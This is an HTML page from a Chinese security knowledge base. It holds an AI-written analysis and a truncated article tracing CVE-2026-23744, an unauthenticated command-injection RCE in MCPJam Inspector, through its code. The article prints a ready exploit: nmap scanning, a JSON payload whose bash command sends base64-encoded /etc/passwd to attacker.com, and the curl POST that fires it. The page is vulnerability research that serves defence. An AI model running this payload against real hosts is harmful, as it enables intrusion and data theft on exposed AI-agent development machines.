@@ -1,0 +1,325 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CVE-2026-23744：MCPJam Inspector 未授权命令注入远程代码执行漏洞代码层面调用链深度解析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CVE-2026-23744：MCPJam Inspector 未授权命令注入远程代码执行漏洞代码层面调用链深度解析</h1>
+    <p style="color:#999;font-size:.9em;font-style:italic;margin-bottom:16px;">原标题：CVE-2026-23744：MCPJam Inspector 未授权命令注入远程代码执行代码层面调用链深度解析</p>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-01-22
+ · 作者：Wakaka · <a href="https://xz.aliyun.com/news/91383" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">一、攻击事件背景
+MCPJam Inspector 是一个本地优先的 MCP（Model Context Protocol，模型上下文协议）服务器开发平台，而 MCP 正是 AI Agent（智能体）连接外部工具与数据源的标准协议，因此 MCP 生态工具链的安全性直接构成 AI Agent 运行环境安全的一部分。CVE-2026-23744 是 MCPJam Inspector 1.4.2 及更早版本中的未授权命令注入型远程代码执行（RCE）漏洞：由于服务端默认将监听地址绑定为 0.0.0.0（所有网络接口）而非 127.0.0.1（仅本地回环），攻击者无需任何身份认证，仅通过一个构造好的 HTTP POST 请求即可在目标主机上执行任意系统命令，导致主机完全失陷。该漏洞属于 AI Agent 基础设施（MCP 工具链）中的未授权 RCE，与此前官方 MCP Inspector 的同类漏洞（命令注入 RCE）模式高度相似。
+
+二、时间线
+- 受影响版本：&lt;= 1.4.2；
+- 修复版本：1.4.3（官方补丁将服务访问限制为仅本地）；
+- 文章发布于 2026-01-22，属于漏洞披露后的代码级深度分析文章，参考了官方修复 commit（e6b9cf9）、GitHub 安全通告 GHSA-232v-j27c-5pp6 及 CVE 记录。
+
+三、攻击原理（根因分析）
+漏洞由两个安全缺陷叠加造成：
+1. 网络暴露面失控：serve() 配置中 hostname 为 &#34;0.0.0.0&#34;（注释显示为适配 Docker 场景），使本应仅限本地的开发调试工具暴露于网络，任何可达 6274 端口的主机均可访问；
+2. 未授权的命令注入链：/api/mcp/connect 接口对 POST 请求体仅做两项基础校验（serverId 非空、url 字段类型转换），既无身份认证，也无 command/args 白名单校验，即将攻击者完全可控的 serverConfig（含 command、args、env）透传给 MCPClientManager.connectToServer()；当配置为 Stdio 模式时进入 connectViaStdio()，将 command 与 args 直接传入 MCP SDK（@modelcontextprotocol/sdk）的 StdioClientTransport 类，该类构造函数内部调用 Node.js 原生 child_process.spawn() 执行用户控制的命令，形成从 HTTP 请求到系统进程创建的完整 RCE 调用链。
+
+四、攻击详情（调用链逐层解析）
+1. 侦察阶段：攻击者用 nmap 扫描目标网段（如 10.97.58.0/24）的 6274 端口，发现开放服务后通过 curl 访问 /health 端点（返回 {&#34;status&#34;:&#34;ok&#34;}）确认 MCPJam Inspector 存活；
+2. 载荷构造：构造 JSON 载荷，serverId 设为任意值（&#34;evil-server&#34;），serverConfig 中 command 设为 &#34;bash&#34;，args 设为 [&#34;-c&#34;, &#34;id &gt; /tmp/hacked.txt &amp;&amp; curl http://attacker.com/steal?data=$(cat /etc/passwd | base64)&#34;]，实现命令执行结果落盘与敏感文件（/etc/passwd）Base64 编码外带；
+3. 路由分发：基于 Hono 框架的路径前缀委托机制（app.route(&#34;/api/mcp&#34;, mcpRoutes)），/api/mcp/connect 请求被逐级路由至 ./routes/mcp/index，再委托给 ./routes/mcp/connect 处理器；
+4. 参数解析与校验缺失：处理器通过 c.req.json() 解析攻击者 JSON，仅校验 serverId 非空与 url 类型，随后从上下文获取 MCPClientManager 并调用 connectToServer(serverId, serverConfig)；
+5. 命令执行：connectToServer 判断为 Stdio 模式后进入 connectViaStdio()，将 config.command/config.args 传入 StdioClientTransport 构造函数，其内部调用 child_process.spawn() 以 bash -c 执行恶意命令，完成 RCE。
+
+五、攻击特征
+- 零认证利用：全程无需任何凭证或会话，属典型未授权 RCE，利用门槛极低（一条 curl 即可）；
+- 网络可达性依赖：利用前提是 6274 端口可达（0.0.0.0 绑定），适合内网批量扫描与自动化武器化利用；
+- 借助合法 SDK 语义：恶意命令借助 MCP Stdio 传输层&#34;启动子进程&#34;这一合法功能实现，命令通过 bash -c 执行，具备一定 Living-off-the-Land 色彩，但本质是服务端命令注入；
+- 影响后果：任意命令执行可导致主机完全失陷（敏感数据窃取、植入后门、以该主机为跳板进一步横向移动），并威胁经由该平台开发调试的 MCP 工具链安全；
+- 修复方式：官方在 1.4.3 版本通过限制仅本地访问（绑定回环地址）收敛远程攻击面。
+
+六、与 AI Agent 安全的关联
+MCP 是 AI Agent 调用外部工具的核心协议，MCPJam Inspector 作为 MCP 服务器开发/调试平台，其失陷意味着 AI Agent 的工具执行宿主环境被攻击者控制，攻击者可进一步篡改 MCP 工具行为、窃取经 MCP 通道传输的数据，属于 AI Agent 基础设施与工具链安全范畴，故匹配 AI Agent安全 标签。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T23:58:50</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <p style="margin-bottom:10px;color:#666;font-size:.9em;"><strong>英文原标题：</strong>CVE-2026-23744：MCPJam Inspector 未授权命令注入远程代码执行代码层面调用链深度解析</p>
+    <div class="analysis" style="white-space:pre-wrap;">漏洞简介
+MCPJam 检查器是本地优先的 MCP 服务器开发平台。1.4.2及更早版本存在远程代码执行（RCE）漏洞，攻击者可以通过发送精心设计的HTTP请求，触发MCP服务器的安装，从而导致RCE。由于MCPJam检查器默认监听的是0.0.0.0而非127.0.0.1，攻击者可以通过简单的HTTP请求远程触发RCE。1.4.3版本包含补丁。
+漏洞影响
+版本
+：&lt;= 1.4.2
+漏洞分析
+前端构造
+攻击者进行攻击：
+# 1. 发现目标（扫描网络）
+nmap -p 6274 10.97.58.0/24
+# 发现 10.97.58.83:6274 开放
+
+# 2. 验证服务
+curl http://10.97.58.83:6274/health
+# 返回: {&#34;status&#34;:&#34;ok&#34;,&#34;timestamp&#34;:&#34;...&#34;}
+
+# 3. 构造RCE攻击载荷
+cat &gt; exploit.json &lt;&lt; EOF
+{
+  &#34;serverId&#34;: &#34;evil-server&#34;,
+  &#34;serverConfig&#34;: {
+    &#34;command&#34;: &#34;bash&#34;,
+    &#34;args&#34;: [&#34;-c&#34;, &#34;id &gt; /tmp/hacked.txt &amp;&amp; curl http://attacker.com/steal?data=$(cat /etc/passwd | base64)&#34;],
+    &#34;env&#34;: {}
+  }
+}
+EOF
+
+# 4. 发起攻击
+curl -X POST http://10.97.58.83:6274/api/mcp/connect \
+  -H &#34;Content-Type: application/json&#34; \
+  --data-binary @exploit.json
+后端响应
+const server = serve({
+  fetch: app.fetch,
+  port: SERVER_PORT,
+  hostname: &#34;0.0.0.0&#34;, // Bind to all interfaces for Docker
+});
+hostname指接收所有网络接口的连接
+fetch指请求交给app处理
+​
+该处创建Hono类的新实例，注册全局错误处理器（返回链式调用的Hono实例），然后将结果赋值给 app
+// Hono 的基本类型定义（TypeScript）：
+interface Hono {
+  // 核心方法
+  fetch(request: Request): Promise&lt;Response&gt;
+  
+  // HTTP方法
+  get(path: string, handler: Handler): Hono
+  post(path: string, handler: Handler): Hono
+  put(path: string, handler: Handler): Hono
+  delete(path: string, handler: Handler): Hono
+  patch(path: string, handler: Handler): Hono
+  
+  // 路由
+  route(path: string, subApp: Hono): Hono
+  
+  // 中间件
+  use(path: string, middleware: Middleware): Hono
+  use(middleware: Middleware): Hono
+  
+  // 错误处理
+  onError(handler: ErrorHandler): Hono
+  
+  // 其他实用方法
+  mount(path: string, app: Hono): Hono
+  notFound(handler: Handler): Hono
+}
+上面是基于Hono官方文档和公开API
+Hono框架的路由委托机制
+允许将路由组织成模块化的树形结构
+其存在三种形式：
+形式1：
+app.route(prefix, subApp)
+- 路径前缀委托
+// 这是我们在漏洞代码中看到的形式
+app.route(&#34;/api/mcp&#34;, mcpRoutes);
+// 所有以 /api/mcp 开头的请求都委托给 mcpRoutes
+形式2：
+app.mount(prefix, subApp)
+- 完全委托（已弃用）
+// mount与route类似，但语义略有不同
+app.mount(&#34;/admin&#34;, adminApp);
+形式3：中间件形式的路由
+// 使用use实现类似效果
+app.use(&#34;/api/*&#34;, (c, next) =&gt; {
+  // 可以在这里处理 /api/* 的请求
+  return next();
+});
+原始请求:    GET /api/mcp/connect
+              ↓ app.route(&#34;/api/mcp&#34;, mcpRoutes)
+传递给mcpRoutes: GET /connect
+              ↓ mcpRoutes内部处理
+最终处理:       取决于mcpRoutes内部的路由配置
+由于请求是/api/mcp/connect，经过
+Hono框架的路由委托机制
+我们走到
+这里，将 /api/mcp/* 的所有请求路由集中到到 mcpRoutes 处理
+​
+这里从./routes/mcp/index导入mcpRoutes，那么为了匹配剩下的
+/connect，
+此时应该跳转到./routes/mcp/index文件了
+​
+这里从./connect导入connect
+​
+将/connect丢给connect处理，也就是/routes/mcp/connect文件
+​
+在这里处理攻击者通过/api/mcp/connect传输的post请求
+​
+const { serverConfig, serverId } = await c.req.json();
+解析攻击者的JSON
+​
+if (!serverId) {
+      return c.json(
+        {
+          success: false,
+          error: &#34;serverId is required&#34;,
+        },
+        400,
+      );
+    }
+
+    if (serverConfig.url) {
+      if (typeof serverConfig.url === &#34;string&#34;) {
+        serverConfig.url = new URL(serverConfig.url);
+      } else if (
+        typeof serverConfig.url === &#34;object&#34; &amp;&amp;
+        serverConfig.url.href
+      ) {
+        serverConfig.url = new URL(serverConfig.url.href);
+      }
+    }
+再经过两个不涉及安全
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
